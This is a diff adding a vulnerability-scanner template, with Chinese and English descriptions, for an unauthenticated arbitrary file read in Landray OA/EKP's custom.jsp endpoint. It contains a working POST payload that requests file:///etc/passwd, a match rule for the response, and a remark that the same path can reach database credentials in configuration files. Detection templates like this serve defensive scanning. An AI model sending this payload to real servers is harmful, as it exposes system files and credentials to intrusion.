@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0518
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /sys/ui/extend/varkind/custom.jsp
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: var={"body":{"file":"file:///etc/passwd"}}
+    AdditionalParams: ""
+    Remark: 以 var 参数提交 file:///etc/passwd，验证模板文件读取是否未鉴权
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: 'root:[x*]?:0:0:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: Landray
+Lang:
+  - java
+Tech:
+  - landray
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OA/EKP custom.jsp 任意文件读取
+    Description: |-
+      蓝凌 OA/EKP 的 /sys/ui/extend/varkind/custom.jsp 模板接口未鉴权，var 参数的
+      body.file 支持任意 URL（含 file:// 协议）：提交 file:///etc/passwd 即在响应中回显文件内容。
+      （**文件内容判定**）：响应命中 root:x:0:0: 即判定任意文件读取成立（同链路亦可读取
+      配置文件拖取数据库凭据）。
+      已知边界：禁用 file:// 协议的修复版漏报；响应编码差异（GBK/UTF-8）不影响 root: 匹配；
+      只读探测。
+    Solution: 升级蓝凌 EKP 到官方修复版本；custom.jsp 的 var 参数白名单化（禁止 file:// 与绝对路径）；接口增加鉴权。
+    AffectedProducts: 蓝凌 OA / EKP V15-V16
+  en:
+    Name: Landray OA/EKP custom.jsp Arbitrary File Read
+    Description: |-
+      The /sys/ui/extend/varkind/custom.jsp template endpoint of Landray OA/EKP is unauthenticated
+      and the var parameter's body.file accepts arbitrary URLs (including file://): submitting file:///etc/passwd
+      echoes the file content in the response.
+      Judgment basis (**file content judgment**): a response containing root:x:0:0: confirms arbitrary file read
+      (the same chain can read configuration files for database credentials).
+      Known limitations: fixed builds disabling file:// miss; response encoding (GBK/UTF-8) does not affect the
+      root: match; read-only probe.
+    Solution: Upgrade Landray EKP to the official fixed version; whitelist the var parameter (no file:// or absolute paths); add authentication.
+    AffectedProducts: Landray OA / EKP V15-V16
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
